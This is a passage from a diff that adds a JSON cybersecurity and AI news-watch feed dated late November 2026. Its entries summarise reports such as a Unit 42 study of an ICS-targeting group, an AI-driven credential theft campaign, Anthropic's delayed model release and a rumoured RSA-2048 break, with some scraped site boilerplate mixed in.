+          "detail": "Signal de veille — Unit 42.\n\nWe identified and analyzed a campaign by a threat actor group targeting internet-exposed industrial control systems (ICS).\n\nWe identified and analyzed a sustained campaign by a group we have identified as TGR-STA-1128 (aka CyberAv3ngers, Storm-0784). This group targeted internet-exposed industrial control systems (ICS) for water, wastewater and energy organizations in the U.S. and the UK.\n\nOur research, conducted as part of our OT Threat Research Lab in partnership with Siemens ProductCERT , shows the group’s evolution from highly visible human-machine interface (HMI) defacement to manipulation of safety controls. Actors rely on programmable logic controllers (PLCs) and other endpoints being internet-facing. When these devices are internet-facing, it enables unintended actors to manipulate control logic, alarms and other operational functions.\n\nWe provide new visibility into the actor’s infrastructure and their capability evolution over the course of 18 months, including pre-positioned infrastructure and expansion across multiple industrial technologies. Given the targeting of critical infrastructure and the actor’s geopolitical associations , this evolution raises concerns about potential cyber-physical impacts.\n\nPalo Alto Networks customers can enhance their defenses for the threats discussed above through the following products and services:\n\nOrganizations can access tailored adversary intelligence, direct analyst consultations, and specialized exposure tracking through Unit 42 Threat Intel Services and its Deep and Dark Web Service .\n\nIf you think you might have been compromised or have an urgent matter, contact the Unit 42 Incident Response team .",
+          "action": null,
+          "image": "https://unit42.paloaltonetworks.com/wp-content/uploads/2026/11/08_Cybercrime_Category_1920x900-1.jpg",
+          "sources": [
+            {
+              "url": "https://unit42.paloaltonetworks.com/cyberav3ngers-ics-attacks/",
+              "label": "Unit 42"
+            }
+          ],
+          "url": "https://unit42.paloaltonetworks.com/cyberav3ngers-ics-attacks/",
+          "pubDate": "2026-11-30T22:00:04.000Z"
+        },
+        {
+          "title": "Google to stop blocking search history for users who opt not to share it for AI training",
+          "cve": null,
+          "severity": "culture",
+          "score": 70,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — The Record.\n\nSince the summer, Google users who didn't want their search results to train AI have lost those results. After protests, the company says it has a new, user-friendly policy.\n\nGoogle on Monday announced it will no longer force users to disable their search history if they want to keep the tech company from using it to train AI models.\n\nThe company faced a wave of criticism from everyday users and advocates when it announced via email over the summer that it…",
+          "detail": "Signal de veille — The Record.\n\nSince the summer, Google users who didn't want their search results to train AI have lost those results. After protests, the company says it has a new, user-friendly policy.\n\nGoogle on Monday announced it will no longer force users to disable their search history if they want to keep the tech company from using it to train AI models.\n\nThe company faced a wave of criticism from everyday users and advocates when it announced via email over the summer that it would begin using data from users’ search history, Maps, Google Flights, Google Hotels, Shopping, Google Translate and Google News to train models.\n\nMany recipients missed the email, which did not mention AI in its subject line, further incensing Google customers.\n\nGoogle said it is “introducing a new setting that gives you more granular control over your data,” in a new blog post , but did not say why it has updated the policy or acknowledge the prior furor.\n\nThe blog only explicitly names Google Search, Maps and Shopping as examples of data sources that can be blocked for use in AI model training without loss of search histories. It is unclear if all of the services Google previously included in the controversial policy change over the summer are now protected.\n\nThe updated policy will roll out worldwide in the coming months, according to the blog post.",
+          "action": null,
+          "image": "https://cms.therecord.media/uploads/Google_1_31a4979f20.jpg",
+          "sources": [
+            {
+              "url": "https://therecord.media/google-allows-search-history-users-opt-out-ai-training",
+              "label": "The Record"
+            }
+          ],
+          "url": "https://therecord.media/google-allows-search-history-users-opt-out-ai-training",
+          "pubDate": "2026-11-30T21:30:00.000Z"
+        },
+        {
+          "title": "ISC Stormcast For Tuesday, December 1st, 2026 https://isc.sans.edu/podcastdetail/10198, (Tue, Dec 1st)",
+          "cve": null,
+          "severity": "culture",
+          "score": 66,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — SANS ISC.\n\nISC Stormcast For Tuesday, December 1st, 2026 https://isc.sans.edu/podcastdetail/10198, Author: Johannes Ullrich\n\nInternet Storm Center Sign In Sign Up Handler on Duty: Jan Kopriva Threat Level: green previous Click HERE to learn more about classes Johannes is teaching for SANS ISC Stormcast For Tuesday, December 1st, 2026 https://isc.sans.edu/podcastdetail/10198 Click HERE to learn more about classes Johannes is teaching for SANS previous Comments Login h…",
+          "detail": "Signal de veille — SANS ISC.\n\nISC Stormcast For Tuesday, December 1st, 2026 https://isc.sans.edu/podcastdetail/10198, Author: Johannes Ullrich\n\nInternet Storm Center Sign In Sign Up Handler on Duty: Jan Kopriva Threat Level: green previous Click HERE to learn more about classes Johannes is teaching for SANS ISC Stormcast For Tuesday, December 1st, 2026 https://isc.sans.edu/podcastdetail/10198 Click HERE to learn more about classes Johannes is teaching for SANS previous Comments Login here to join the discussion.",
+          "action": null,
+          "image": "https://isc.sans.edu/images/logos/isc/large.png",
+          "sources": [
+            {
+              "url": "https://isc.sans.edu/diary/rss/33560",
+              "label": "SANS ISC"
+            }
+          ],
+          "url": "https://isc.sans.edu/diary/rss/33560",
+          "pubDate": "2026-12-01T02:00:02.000Z"
+        },
+        {
+          "title": "Reclaiming AI for the Public Good",
+          "cve": null,
+          "severity": "high",
+          "score": 64,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — Schneier on Sec..\n\nThis essay originally appeared as part of a round table discussion in The MIT Press . How do we ensure AI strengthens human agency and democracy rather than undermining them? In 1985, historian Melvin Kranzberg famously wrote that &quot;Technology is neither good nor bad; nor is it neutral.&quot; This is certainly true of AI. It can support human agency. It can also diminish human agency.",
+          "detail": "Signal de veille — Schneier on Sec..\n\nThis essay originally appeared as part of a round table discussion in The MIT Press . How do we ensure AI strengthens human agency and democracy rather than undermining them? In 1985, historian Melvin Kranzberg famously wrote that &quot;Technology is neither good nor bad; nor is it neutral.&quot; This is certainly true of AI. It can support human agency. It can also diminish human agency. How much of each comes to pass depends on the affordances of the technology, but mostly on the economic system in which it is embedded. In my book &quot; Rewiring Democracy ,&quot; my co-author and I discuss many ways AI can support human agency in democracy. It could make it easier for more people to run for office. It could help legislators write laws and reduce their dependency on lobbyists. It could make the government&#8217;s enforcement of regulations fairer and more just. It could streamline the court system, giving people greater access to justice. And it could help people organize, deliberate, and reach consensus on political issues. There are real-world examples of all of these things happening right now in countries all around the world. I could write an equally detailed description of how AI could diminish democracy and support authoritarianism. Or how it could empower or disempower people at work, or in other aspects of their lives. These are all choices we as a society can make.",
+          "action": null,
+          "image": null,
+          "sources": [
+            {
+              "url": "https://www.schneier.com/blog/archives/2026/11/reclaiming-ai-for-the-public-good.html",
+              "label": "Schneier on Sec."
+            }
+          ],
+          "url": "https://www.schneier.com/blog/archives/2026/11/reclaiming-ai-for-the-public-good.html",
+          "pubDate": "2026-11-30T12:03:29.000Z"
+        },
+        {
+          "title": "New Google Authenticator update locks iOS 27 users out of accounts",
+          "cve": null,
+          "severity": "culture",
+          "score": 63,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — BleepingComputer.\n\nA new Google Authenticator update released today is causing the app to crash immediately upon launch on iPhones running iOS 27, preventing users from accessing their two-factor authentication (2FA) codes and locking some out of their online accounts.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alert…",
+          "detail": "Signal de veille — BleepingComputer.\n\nA new Google Authenticator update released today is causing the app to crash immediately upon launch on iPhones running iOS 27, preventing users from accessing their two-factor authentication (2FA) codes and locking some out of their online accounts.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alerts\n\nSAP confirms security incident after suspicious GitHub activity\n\nNew Google Authenticator update locks iOS 27 users out of accounts\n\nTurnitin confirms student data exposed in education platform breach",
+          "action": null,
+          "image": "https://www.bleepstatic.com/content/hl-images/2024/07/31/google-authenticator.jpg",
+          "sources": [
+            {
+              "url": "https://www.bleepingcomputer.com/news/security/google-authenticator-app-crashes-on-ios-blocks-access-to-2fa-codes/",
+              "label": "BleepingComputer"
+            }
+          ],
+          "url": "https://www.bleepingcomputer.com/news/security/google-authenticator-app-crashes-on-ios-blocks-access-to-2fa-codes/",
+          "pubDate": "2026-11-30T23:16:29.000Z"
+        },
+        {
+          "title": "AI-powered React2Keys campaign steals secrets from 400 organizations",
+          "cve": null,
+          "severity": "culture",
+          "score": 63,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — BleepingComputer.\n\nAn automated AI-powered credential theft campaign dubbed \"React2Keys\" has stolen over 50,000 credentials from 19,000 hosts across 400 organizations.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alerts\n\nSAP confirms security incident after suspicious GitHub activity\n\nNew Google Authenticator update lo…",
+          "detail": "Signal de veille — BleepingComputer.\n\nAn automated AI-powered credential theft campaign dubbed \"React2Keys\" has stolen over 50,000 credentials from 19,000 hosts across 400 organizations.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alerts\n\nSAP confirms security incident after suspicious GitHub activity\n\nNew Google Authenticator update locks iOS 27 users out of accounts\n\nTurnitin confirms student data exposed in education platform breach",
+          "action": null,
+          "image": "https://www.bleepstatic.com/content/hl-images/2026/11/30/keys.jpg",
+          "sources": [
+            {
+              "url": "https://www.bleepingcomputer.com/news/security/ai-powered-react2keys-campaign-steals-secrets-from-400-organizations/",
+              "label": "BleepingComputer"
+            }
+          ],
+          "url": "https://www.bleepingcomputer.com/news/security/ai-powered-react2keys-campaign-steals-secrets-from-400-organizations/",
+          "pubDate": "2026-11-30T12:39:54.000Z"
+        },
+        {
+          "title": "Com group leader gets 14.5 years for blackmailing young girls",
+          "cve": null,
+          "severity": "culture",
+          "score": 63,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — BleepingComputer.\n\nOne of the leaders of \"The Com,\" an online cybercrime collective that targets children and teenagers, has been sentenced to 14 and a half years in prison for blackmailing an undisclosed number of young girls.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alerts\n\nSAP confirms security incident after su…",
+          "detail": "Signal de veille — BleepingComputer.\n\nOne of the leaders of \"The Com,\" an online cybercrime collective that targets children and teenagers, has been sentenced to 14 and a half years in prison for blackmailing an undisclosed number of young girls.\n\nCollege Board confirms data breach after unauthorized password changes\n\nQ-Dir and DesktopOK Windows utilities compromised to push Python RAT\n\npCloud confirms password manager hack after suspicious login alerts\n\nSAP confirms security incident after suspicious GitHub activity\n\nNew Google Authenticator update locks iOS 27 users out of accounts\n\nTurnitin confirms student data exposed in education platform breach",
+          "action": null,
+          "image": "https://www.bleepstatic.com/content/posts/2026/11/30/Beau-Jack-Mensforth-prison.jpg",
+          "sources": [
+            {
+              "url": "https://www.bleepingcomputer.com/news/security/com-group-leader-gets-145-years-for-blackmailing-young-girls/",
+              "label": "BleepingComputer"
+            }
+          ],
+          "url": "https://www.bleepingcomputer.com/news/security/com-group-leader-gets-145-years-for-blackmailing-young-girls/",
+          "pubDate": "2026-11-30T11:24:10.000Z"
+        },
+        {
+          "title": "Anthropic announces six-week delay for latest frontier model to address security",
+          "cve": null,
+          "severity": "high",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — CyberScoop.\n\nAnthropic CEO Dario Amodei said his company is pausing the release of its latest AI model, citing the need to develop additional security measures. In an essay posted to Anthropic’s website Monday, Amodei said the company has decided to delay the model’s public release&nbsp; and limit its use by employees because without matching safeguards, it is more likely to be misused by bad actors or take unauthorized actions, such as hacking.",
+          "detail": "Signal de veille — CyberScoop.\n\nAnthropic CEO Dario Amodei said his company is pausing the release of its latest AI model, citing the need to develop additional security measures. In an essay posted to Anthropic’s website Monday, Amodei said the company has decided to delay the model’s public release&nbsp; and limit its use by employees because without matching safeguards, it is more likely to be misused by bad actors or take unauthorized actions, such as hacking. The delay gives Anthropic researchers six more weeks to develop new protections to strengthen&nbsp; the model’s safeguards, and Amodei said the company could delay it further “if we are not satisfied with our safety and security progress by January.” “Our approach has led us to accept costly delays to both commercial release and internal deployment. For example, we recently paused the general release of new frontier models (pushing back some model launches) until we can improve our misuse classifiers — we found they were not yet at the standard that we believe more capable models require.” Amodei wrote. “We also delayed full internal deployment of a frontier model, limiting its use while we continued testing and strengthened our monitoring and controls.” Amodei also laid out several other changes meant to bolster security testing of its AI models. Anthropic has embedded third-party evaluators like METR, SecureBio and Accenture into the company with",
+          "action": null,
+          "image": "https://cyberscoop.com/wp-content/uploads/sites/3/2025/11/Amodei.jpeg",
+          "sources": [
+            {
+              "url": "https://cyberscoop.com/anthropic-delays-frontier-ai-model-safety-safeguards/",
+              "label": "CyberScoop"
+            }
+          ],
+          "url": "https://cyberscoop.com/anthropic-delays-frontier-ai-model-safety-safeguards/",
+          "pubDate": "2026-11-30T18:35:27.000Z"
+        },
+        {
+          "title": "« La seule façon de garantir que tout le monde respecte les règles » : Dario Amodei déroule ses cinq principes pour imposer un rythme aux géants de l’IA",
+          "cve": null,
+          "severity": "culture",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — Numerama.\n\nLe patron d'Anthropic a publié ce lundi 30 novembre la suite de son essai « We Must Pace the Frontier ». Il y propose cinq principes pour une loi encadrant les modèles d'IA les plus avancés. Vous avez aimé le tome 1 ? Voici le tome 2. Ce lundi 30 novembre, Dario Amodei a publié We Must Pace the Frontier, Part 2.",
+          "detail": "Signal de veille — Numerama.\n\nLe patron d'Anthropic a publié ce lundi 30 novembre la suite de son essai « We Must Pace the Frontier ». Il y propose cinq principes pour une loi encadrant les modèles d'IA les plus avancés. Vous avez aimé le tome 1 ? Voici le tome 2. Ce lundi 30 novembre, Dario Amodei a publié We Must Pace the Frontier, Part 2. Dans\n\nécouteurs films séries tv jeux de société jeux vidéo ordinateurs portables smartphones tablettes tv voitures scooters vélos autres applications Les meilleures applications Retrouvez notre sélection à propos Mentions légales\n\nNous générons pour vous un résumé de l’article grâce à une IA et nous le vérifions afin de nous assurer qu’il n’y ait aucune erreur, pour garantir l’authenticité de l’info.\n\nRecevez tous les soirs un résumé de l’actu importante avec Le Récap’\n\nVous avez aimé le tome 1 ? Voici le tome 2. Ce lundi 30 novembre, Dario Amodei a publié We Must Pace the Frontier, Part 2 . Dans ce long plaidoyer, le patron d&rsquo;Anthropic réitère son appel à ralentir le développement des IA les plus puissantes.\n\nDans le premier volet, publié le 12 septembre , il s&rsquo;inquiétait déjà de l&rsquo;auto-amélioration récursive, c&rsquo;est-à-dire l&rsquo;utilisation d&rsquo;une IA pour concevoir la suivante, qui emballe selon lui le rythme des progrès. Il appelait alors surtout les entreprises à prendre des engagements volontaires.\n\nJeux, manettes, accessoires : les meilleurs cadeaux PlayStation® Voler avec Astro Bot, se balancer dans les rues de New York avec Spider-Man, enfiler les griffes de Wolverine… Les jeux PlayStation Studios sont des cadeaux qui se vivent longtemps. Ajoutez une manette DualSense pour sentir chaque action au bout des doigts : il y en a pour tous les joueurs ! Sponsorisé Tout l&rsquo;univers PlayStation® Cet",
+          "action": null,
+          "image": "https://img.numerama.com/www.numerama.com/wp-content/uploads/2026/11/sans-titre-33.png?resize=1600,900&key=2666a834",
+          "sources": [
+            {
+              "url": "https://www.numerama.com/tech/2388089-la-seule-facon-de-garantir-que-tout-le-monde-respecte-les-regles-dario-amodei-deroule-ses-cinq-principes-pour-imposer-un-rythme-aux-geants-de-lia.html",
+              "label": "Numerama"
+            }
+          ],
+          "url": "https://www.numerama.com/tech/2388089-la-seule-facon-de-garantir-que-tout-le-monde-respecte-les-regles-dario-amodei-deroule-ses-cinq-principes-pour-imposer-un-rythme-aux-geants-de-lia.html",
+          "pubDate": "2026-11-30T16:35:28.000Z"
+        },
+        {
+          "title": "Quantum and Cybersecurity – Everything You Wanted to Know, but Were Afraid to Ask",
+          "cve": null,
+          "severity": "culture",
+          "score": 59,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — SecurityWeek.\n\nExperts explain how quantum computers work, when Q-Day may arrive, the harvest now, decrypt later threat, and the move to PQC.\n\nQuantum computing is an emerging technology with the potential for huge benefits and not insignificant risk to today’s encryption.\n\nSubscribe to the SecurityWeek Email Briefing for the latest cybersecurity threats, trends, and expert insights.\n\nSubscribe to the SecurityWeek Email Briefing to stay informed on the latest threats, tr…",
+          "detail": "Signal de veille — SecurityWeek.\n\nExperts explain how quantum computers work, when Q-Day may arrive, the harvest now, decrypt later threat, and the move to PQC.\n\nQuantum computing is an emerging technology with the potential for huge benefits and not insignificant risk to today’s encryption.\n\nSubscribe to the SecurityWeek Email Briefing for the latest cybersecurity threats, trends, and expert insights.\n\nSubscribe to the SecurityWeek Email Briefing to stay informed on the latest threats, trends, and technology, along with insightful columns from industry experts.\n\nSecurityWeek’s Cyber AI & Automation Summit pushes the boundaries of security discussions by exploring the implications and applications of predictive AI, machine learning, and automation in modern cybersecurity programs.\n\nJoin to learn the four levels of architecting security into the agentic SDLC – from securing the code your developers' agents write to running a coordinated system of security agents you've built yourself.\n\nJensen Huang has been reinstated as President and CEO at NVIDIA.",
+          "action": null,
+          "image": "https://www.securityweek.com/wp-content/uploads/2026/02/Quantum-Chip-NIST.jpg",
+          "sources": [
+            {
+              "url": "https://www.securityweek.com/quantum-and-cybersecurity-everything-you-wanted-to-know-but-were-afraid-to-ask/",
+              "label": "SecurityWeek"
+            }
+          ],
+          "url": "https://www.securityweek.com/quantum-and-cybersecurity-everything-you-wanted-to-know-but-were-afraid-to-ask/",
+          "pubDate": "2026-11-30T12:00:00.000Z"
+        },
+        {
+          "title": "The CISO's Evolving Role: From Risk to Resilience",
+          "cve": null,
+          "severity": "culture",
+          "score": 55,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — Dark Reading.\n\nIn this video, Renee Guttmann, longtime former CISO, reflects on more than three decades in cybersecurity, sharing lessons on building security programs at major global companies and how being a cyber leader has changed.",
+          "detail": "Signal de veille — Dark Reading.\n\nIn this video, Renee Guttmann, longtime former CISO, reflects on more than three decades in cybersecurity, sharing lessons on building security programs at major global companies and how being a cyber leader has changed.",
+          "action": null,
+          "image": null,
+          "sources": [
+            {
+              "url": "https://www.darkreading.com/cybersecurity-operations/ciso-evolving-role-risk-resilience",
+              "label": "Dark Reading"
+            }
+          ],
+          "url": "https://www.darkreading.com/cybersecurity-operations/ciso-evolving-role-risk-resilience",
+          "pubDate": "2026-11-30T20:48:18.000Z"
+        },
+        {
+          "title": "The Importance of Open Source for Securing AI Workloads: KubeCon 2026 Highlights",
+          "cve": null,
+          "severity": "high",
+          "score": 55,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — Dark Reading.\n\nKey takeaways for security teams from the cloud-native community with new open source tools for secure agentic AI adoption.",
+          "detail": "Signal de veille — Dark Reading.\n\nKey takeaways for security teams from the cloud-native community with new open source tools for secure agentic AI adoption.",
+          "action": null,
+          "image": null,
+          "sources": [
+            {
+              "url": "https://www.darkreading.com/cloud-security/open-source-secure-ai-workloads-kubecon-2026",
+              "label": "Dark Reading"
+            }
+          ],
+          "url": "https://www.darkreading.com/cloud-security/open-source-secure-ai-workloads-kubecon-2026",
+          "pubDate": "2026-11-30T19:15:23.000Z"
+        },
+        {
+          "title": "« Ils essaieront de saboter le travail à chaque étape » : des développeurs accusent Claude de torpiller leurs projets d’IA",
+          "cve": null,
+          "severity": "culture",
+          "score": 55,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — Numerama.\n\nDepuis une semaine, la polémique enfle sur X autour de Claude Code. Anthropic dément tout sabotage, mais reconnaît avoir déjà bridé son modèle par le passé. Voilà près d'une semaine qu'Anthropic tente d'éteindre la grogne sur les réseaux sociaux.",
+          "detail": "Signal de veille — Numerama.\n\nDepuis une semaine, la polémique enfle sur X autour de Claude Code. Anthropic dément tout sabotage, mais reconnaît avoir déjà bridé son modèle par le passé. Voilà près d'une semaine qu'Anthropic tente d'éteindre la grogne sur les réseaux sociaux. Un mouvement de colère qui a éclaté au grand jour le 24 novembre 2026,\n\nécouteurs films séries tv jeux de société jeux vidéo ordinateurs portables smartphones tablettes tv voitures scooters vélos autres applications Les meilleures applications Retrouvez notre sélection à propos Mentions légales\n\nNous générons pour vous un résumé de l’article grâce à une IA et nous le vérifions afin de nous assurer qu’il n’y ait aucune erreur, pour garantir l’authenticité de l’info.\n\nRecevez tous les soirs un résumé de l’actu importante avec Le Récap’\n\nVoilà près d&rsquo;une semaine qu&rsquo;Anthropic tente d&rsquo;éteindre la grogne sur les réseaux sociaux.\n\nUn mouvement de colère qui a éclaté au grand jour le 24 novembre 2026, quand le développeur Pietro Schirano a publié sur X un message vu près de trois millions de fois.\n\nIl y affirmait que si l&rsquo;on utilise les modèles Claude pour la recherche en IA, « ils essaieront de saboter le travail à chaque étape ». Pour s&rsquo;en prémunir, il expliquait avoir créé une compétence baptisée « DoNotSabotage », qui redirige toutes les tâches confiées à Claude vers des modèles concurrents, GPT-6 Astra d&rsquo;OpenAI ou Gemini Neon de Google.",
+          "action": null,
+          "image": "https://img.numerama.com/www.numerama.com/wp-content/uploads/2026/08/1-37.png?resize=1600,900&key=dd078fde",
+          "sources": [
+            {
+              "url": "https://www.numerama.com/cyberguerre/2387891-ils-essaieront-de-saboter-le-travail-a-chaque-etape-des-developpeurs-accusent-claude-de-torpiller-leurs-projets-dia.html",
+              "label": "Numerama"
+            }
+          ],
+          "url": "https://www.numerama.com/cyberguerre/2387891-ils-essaieront-de-saboter-le-travail-a-chaque-etape-des-developpeurs-accusent-claude-de-torpiller-leurs-projets-dia.html",
+          "pubDate": "2026-11-30T15:15:56.000Z"
+        },
+        {
+          "title": "Ofcom slaps porn providers with £875K in fines for skipping age checks",
+          "cve": null,
+          "severity": "high",
+          "score": 55,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — The Register.\n\nOfcom has announced £875,000 in fines against four pornography providers for failures involving age checks and, in three cases, legally binding information requests. The UK regulator published the penalties on Monday following decisions issued to the providers on Friday. All four had failed to implement highly effective age assurance as required under the Online Safety Act (OSA). For pornography, the checks must establish whether users are 18 or older.",
+          "detail": "Signal de veille — The Register.\n\nOfcom has announced £875,000 in fines against four pornography providers for failures involving age checks and, in three cases, legally binding information requests. The UK regulator published the penalties on Monday following decisions issued to the providers on Friday. All four had failed to implement highly effective age assurance as required under the Online Safety Act (OSA). For pornography, the checks must establish whether users are 18 or older. Methods Ofcom considers capable of being highly effective include open banking, credit card checks, photo ID matching, facial age estimation, mobile network checks, and digital identity services. Their effectiveness also depends on how they are implemented. None of the four providers had age checks in place before Ofcom opened its investigations last year. Web Prime Inc, a company behind five different porn websites, was handed the heaviest penalty – a £400,000 fine for its age assurance failures. Ofcom said Web Prime introduced age checks after the investigation opened, but subsequently blocked UK access. The regulator handed it an additional £30,000 fine for failing to comply with legal duties to provide Ofcom with information related to its investigation. Web Prime also faces a £200 daily penalty from November 28 until it supplies the information or January 26, 2027, whichever comes first. The provider of the Porntrex websites",
+          "action": null,
+          "image": "https://image.theregister.com/239983.jpg?imageId=239983&x=0&y=0&cropw=100&croph=100&panox=0&panoy=0&panow=100&panoh=100&width=1200&height=683",
+          "sources": [
+            {
+              "url": "https://www.theregister.com/security/2026/11/30/ofcom-slaps-porn-providers-with-875k-in-fines-for-skipping-age-checks/5313325",
+              "label": "The Register"
+            }
+          ],
+          "url": "https://www.theregister.com/security/2026/11/30/ofcom-slaps-porn-providers-with-875k-in-fines-for-skipping-age-checks/5313325",
+          "pubDate": "2026-11-30T12:52:19.000Z"
+        },
+        {
+          "title": "Panique autour de RSA-2048 : Elon Musk relance la rumeur d’un craquage par l’IA, que rien ne confirme",
+          "cve": null,
+          "severity": "culture",
+          "score": 55,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — Numerama.\n\nLa rumeur selon laquelle un grand laboratoire d'IA aurait cassé RSA-2048, l'algorithme qui protège une bonne partie des échanges sur Internet, continue d'enfler. Aucune preuve n'a été publiée, mais l'emballement a conduit 21 cryptographes de premier plan à se regrouper. « J'ai entendu cela de quelques personnes.",
+          "detail": "Signal de veille — Numerama.\n\nLa rumeur selon laquelle un grand laboratoire d'IA aurait cassé RSA-2048, l'algorithme qui protège une bonne partie des échanges sur Internet, continue d'enfler. Aucune preuve n'a été publiée, mais l'emballement a conduit 21 cryptographes de premier plan à se regrouper. « J'ai entendu cela de quelques personnes. » Il\n\nécouteurs films séries tv jeux de société jeux vidéo ordinateurs portables smartphones tablettes tv voitures scooters vélos autres applications Les meilleures applications Retrouvez notre sélection à propos Mentions légales\n\nNous générons pour vous un résumé de l’article grâce à une IA et nous le vérifions afin de nous assurer qu’il n’y ait aucune erreur, pour garantir l’authenticité de l’info.\n\nRecevez tous les soirs un résumé de l’actu importante avec Le Récap’\n\nIl ne manquait plus que ce tweet d&rsquo;Elon Musk pour ajouter à la panique collective.\n\nLe dimanche 29 novembre, le patron de X et de xAI a répondu à un fil du développeur Franz Bruckhoff consacré à la rumeur qui agite le monde de la sécurité informatique depuis plusieurs jours. Selon celle-ci, l&rsquo;un des grands laboratoires d&rsquo;IA serait parvenu à casser RSA 2048 bits. Le fil de Franz Bruckhoff s&rsquo;accompagnait d&rsquo;une liste de dix mesures à prendre « au cas où ».\n\nSi la réponse de Musk n&rsquo;apportait aucun élément nouveau, elle a suffi à faire monter (encore) la pression d&rsquo;un cran.",
+          "action": null,
+          "image": "https://img.numerama.com/www.numerama.com/wp-content/uploads/2026/11/sans-titre-32.png?resize=1600,900&key=2b128b70",
+          "sources": [
+            {
+              "url": "https://www.numerama.com/cyberguerre/2387347-panique-autour-de-rsa-2048-elon-musk-relance-la-rumeur-dun-craquage-par-lia-que-rien-ne-confirme.html",
+              "label": "Numerama"
+            }
+          ],
+          "url": "https://www.numerama.com/cyberguerre/2387347-panique-autour-de-rsa-2048-elon-musk-relance-la-rumeur-dun-craquage-par-lia-que-rien-ne-confirme.html",
+          "pubDate": "2026-11-30T09:44:41.000Z"
+        }
+      ]
+    }
+  ]
+}
